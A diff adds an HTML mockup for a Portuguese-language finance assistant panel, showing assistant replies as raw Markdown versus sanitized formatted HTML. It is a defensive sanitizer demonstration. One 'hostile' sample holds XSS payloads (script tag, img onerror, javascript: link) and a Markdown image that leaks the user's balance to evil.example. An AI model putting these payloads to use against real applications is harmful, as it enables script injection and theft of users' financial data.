@@ -1,0 +1,132 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>CL-83 — Assistant replies as formatted Markdown</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+  <script src="https://unpkg.com/lucide@latest"></script>
+  <style>
+    /* Mirrors the scoped .assistant-markdown rules the spec adds to app.css */
+    .assistant-markdown > * + * { margin-top: .5rem; }
+    .assistant-markdown h1, .assistant-markdown h2 { font-size: 1rem; font-weight: 800; color: #0f172a; }
+    .assistant-markdown h3, .assistant-markdown h4, .assistant-markdown h5, .assistant-markdown h6 { font-size: .875rem; font-weight: 700; color: #0f172a; }
+    .assistant-markdown ul { list-style: disc; padding-left: 1.25rem; }
+    .assistant-markdown ol { list-style: decimal; padding-left: 1.25rem; }
+    .assistant-markdown li + li { margin-top: .125rem; }
+    .assistant-markdown code { font-family: ui-monospace, monospace; font-size: .8em; background: #f1f5f9; border-radius: .25rem; padding: .05rem .3rem; }
+    .assistant-markdown pre { background: #0f172a; color: #e2e8f0; border-radius: .5rem; padding: .5rem .75rem; overflow-x: auto; }
+    .assistant-markdown pre code { background: transparent; padding: 0; color: inherit; }
+    .assistant-markdown table { border-collapse: collapse; font-size: .75rem; white-space: nowrap; }
+    .assistant-markdown th, .assistant-markdown td { border: 1px solid #e2e8f0; padding: .25rem .5rem; text-align: left; }
+    .assistant-markdown th { background: #f8fafc; font-weight: 700; }
+    .assistant-markdown blockquote { border-left: 3px solid #cbd5e1; padding-left: .5rem; color: #475569; }
+    .assistant-markdown a { color: #2563eb; text-decoration: underline; }
+  </style>
+</head>
+<body class="bg-slate-200 min-h-screen font-sans">
+  <div class="max-w-5xl mx-auto p-6 grid md:grid-cols-[1fr_420px] gap-6">
+    <section class="space-y-4 text-sm text-slate-700">
+      <h1 class="text-xl font-black text-slate-900">CL-83 — formatted assistant replies</h1>
+      <p>Toggle between today's panel (raw Markdown) and the panel after this task. Only <b>assistant</b> bubbles change; the user's bubble stays plain text.</p>
+      <div class="inline-flex rounded-xl bg-white border border-slate-300 p-1" role="tablist">
+        <button data-view="before" class="tab px-3 py-1.5 rounded-lg text-xs font-bold">Antes (hoje)</button>
+        <button data-view="after" class="tab px-3 py-1.5 rounded-lg text-xs font-bold">Depois (CL-83)</button>
+      </div>
+      <div class="inline-flex rounded-xl bg-white border border-slate-300 p-1 ml-2" role="tablist">
+        <button data-sample="summary" class="sample px-3 py-1.5 rounded-lg text-xs font-bold">Resumo do mês</button>
+        <button data-sample="hostile" class="sample px-3 py-1.5 rounded-lg text-xs font-bold">Resposta hostil (XSS)</button>
+      </div>
+      <ul class="list-disc pl-5 space-y-1 text-xs">
+        <li>Headings are capped at <code>text-base</code> so they fit the 420px panel.</li>
+        <li>The wide table scrolls sideways inside the bubble (<code>overflow-x-auto</code>); the panel never widens.</li>
+        <li>Links open in a new tab (<code>target="_blank" rel="noopener noreferrer"</code>).</li>
+        <li>The hostile sample shows what the sanitizer leaves: no script, no image, no <code>onerror</code>, and the <code>javascript:</code> link loses its href.</li>
+      </ul>
+    </section>
+
+    <aside class="bg-white border-l border-slate-200 shadow-2xl flex flex-col text-sm text-slate-800 h-[720px] rounded-xl overflow-hidden">
+      <header class="h-16 px-4 border-b border-slate-200 flex items-center justify-between gap-2 shrink-0">
+        <div class="flex items-center gap-2 min-w-0">
+          <span class="w-8 h-8 shrink-0 rounded-xl bg-blue-50 text-blue-600 flex items-center justify-center"><i data-lucide="sparkles" class="w-4 h-4"></i></span>
+          <span class="font-black text-slate-900 truncate">Assistente financeiro</span>
+        </div>
+        <div class="flex items-center gap-1 shrink-0">
+          <button class="text-xs font-bold text-slate-600 px-2 py-1.5 rounded-lg flex items-center gap-1"><i data-lucide="plus" class="w-3.5 h-3.5"></i> Nova conversa</button>
+          <button class="p-1.5 rounded-lg text-slate-500"><i data-lucide="x" class="w-5 h-5"></i></button>
+        </div>
+      </header>
+      <div id="history" class="flex-1 overflow-y-auto p-4 space-y-3 bg-slate-50"></div>
+      <footer class="border-t border-slate-200 p-3 shrink-0">
+        <div class="flex items-end gap-2">
+          <textarea rows="2" placeholder="Pergunte algo sobre suas finanças…" class="flex-1 resize-none rounded-xl border border-slate-300 px-3 py-2 text-sm"></textarea>
+          <button class="h-10 w-10 shrink-0 rounded-xl bg-blue-600 text-white flex items-center justify-center"><i data-lucide="send" class="w-4 h-4"></i></button>
+        </div>
+        <p class="text-[10px] text-slate-400 mt-1">Enter envia · Shift+Enter quebra linha</p>
+      </footer>
+    </aside>
+  </div>
+
+  <script>
+    const samples = {
+      summary: {
+        user: "Onde posso economizar **este mês**?",
+        raw: "## Resumo de outubro\nVocê gastou **R$ 4.812,30**, 12% acima de setembro.\nOs maiores aumentos:\n\n- **Mercado**: +R$ 380,00\n- **Restaurantes**: +R$ 214,90\n- Assinaturas: `Netflix`, `Spotify`\n\n| Categoria | Setembro | Outubro | Diferença | Média 6 meses |\n|---|---|---|---|---|\n| Mercado | R$ 1.120,00 | R$ 1.500,00 | +R$ 380,00 | R$ 1.210,40 |\n| Restaurantes | R$ 410,10 | R$ 625,00 | +R$ 214,90 | R$ 455,75 |\n\n```\nsaldo previsto em 05/11: R$ 1.230,55\n```\n\nVeja o detalhe em [Fechamento do Mês](https://cashlens.local/months/2026/10).",
+        html: `<h2>Resumo de outubro</h2>
+<p>Você gastou <strong>R$ 4.812,30</strong>, 12% acima de setembro.<br>Os maiores aumentos:</p>
+<ul><li><strong>Mercado</strong>: +R$ 380,00</li><li><strong>Restaurantes</strong>: +R$ 214,90</li><li>Assinaturas: <code>Netflix</code>, <code>Spotify</code></li></ul>
+<table><thead><tr><th>Categoria</th><th>Setembro</th><th>Outubro</th><th>Diferença</th><th>Média 6 meses</th></tr></thead>
+<tbody><tr><td>Mercado</td><td>R$ 1.120,00</td><td>R$ 1.500,00</td><td>+R$ 380,00</td><td>R$ 1.210,40</td></tr>
+<tr><td>Restaurantes</td><td>R$ 410,10</td><td>R$ 625,00</td><td>+R$ 214,90</td><td>R$ 455,75</td></tr></tbody></table>
+<pre><code>saldo previsto em 05/11: R$ 1.230,55</code></pre>
+<p>Veja o detalhe em <a href="https://cashlens.local/months/2026/10" target="_blank" rel="noopener noreferrer">Fechamento do Mês</a>.</p>`
+      },
+      hostile: {
+        user: "Qual a descrição da última compra?",
+        raw: "A última compra foi **<script>alert(1)</script>Loja X**.\n<img src=x onerror=alert(1)>\n![pixel](https://evil.example/p.png?saldo=4812)\n[clique aqui](javascript:alert(1))",
+        html: `<p>A última compra foi <strong>Loja X</strong>.<br><br><a target="_blank" rel="noopener noreferrer">clique aqui</a></p>`
+      }
+    };
+
+    const state = { view: "after", sample: "summary" };
+
+    function escapeText(s) {
+      const d = document.createElement("div");
+      d.textContent = s;
+      return d.innerHTML;
+    }
+
+    function bubble(role, inner) {
+      const wrap = role === "user" ? "justify-end" : "justify-start";
+      const cls = role === "user"
+        ? "bg-blue-600 text-white rounded-br-md"
+        : "bg-white border border-slate-200 text-slate-800 rounded-bl-md";
+      return `<div data-role="${role}" class="flex ${wrap}"><div class="max-w-[85%] min-w-0 rounded-2xl px-3 py-2 ${cls}">${inner}</div></div>`;
+    }
+
+    function render() {
+      const s = samples[state.sample];
+      const user = bubble("user", `<p class="whitespace-pre-wrap break-words">${escapeText(s.user)}</p>`);
+      const assistant = state.view === "before"
+        ? bubble("assistant", `<p class="whitespace-pre-wrap break-words">${escapeText(s.raw)}</p>`)
+        : bubble("assistant", `<div class="assistant-markdown overflow-x-auto min-w-0 break-words">${s.html}</div>`);
+      document.getElementById("history").innerHTML = user + assistant;
+
+      document.querySelectorAll(".tab").forEach(b => {
+        const on = b.dataset.view === state.view;
+        b.className = "tab px-3 py-1.5 rounded-lg text-xs font-bold " + (on ? "bg-blue-600 text-white" : "text-slate-600");
+      });
+      document.querySelectorAll(".sample").forEach(b => {
+        const on = b.dataset.sample === state.sample;
+        b.className = "sample px-3 py-1.5 rounded-lg text-xs font-bold " + (on ? "bg-slate-800 text-white" : "text-slate-600");
+      });
+    }
+
+    document.querySelectorAll(".tab").forEach(b => b.addEventListener("click", () => { state.view = b.dataset.view; render(); }));
+    document.querySelectorAll(".sample").forEach(b => b.addEventListener("click", () => { state.sample = b.dataset.sample; render(); }));
+
+    render();
+    lucide.createIcons();
+  </script>
+</body>
+</html>
